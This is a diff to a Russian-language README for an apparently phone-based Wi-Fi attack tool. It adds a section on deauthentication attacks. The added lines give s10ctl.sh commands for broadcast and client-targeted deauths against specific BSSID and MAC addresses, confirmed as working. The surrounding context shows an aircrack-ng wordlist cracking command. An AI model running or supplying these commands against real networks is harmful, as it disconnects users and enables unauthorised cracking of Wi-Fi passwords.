@@ -65,6 +65,21 @@ nmcli connection down FoxVs; sleep 3; nmcli connection up FoxVs
 aircrack-ng -w rockyou.txt -b <BSSID> mon.pcap
 ```
 
+### Деауты (кнопка 3)
+
+Скрипт сам переключает прошивку на nexmon, шлёт деауты и возвращает мониторную —
+без перезагрузки (переключение ~15-20 с, Wi-Fi на это время отключается):
+
+```sh
+# broadcast-деаут всей сети
+s10ctl.sh deauth 88:9E:96:8A:C7:0E 20
+# точечный деаут конкретного клиента
+s10ctl.sh deauth 88:9E:96:8A:C7:0E 00:25:D3:D0:11:65 20
+```
+
+Проверено: после деаутов клиент отваливается (`deauthenticated ... Reason: 7`),
+прошивка автоматически возвращается на мониторную Samsung.
+
 ### Инъекция (nexmon FW)
 
 ```sh
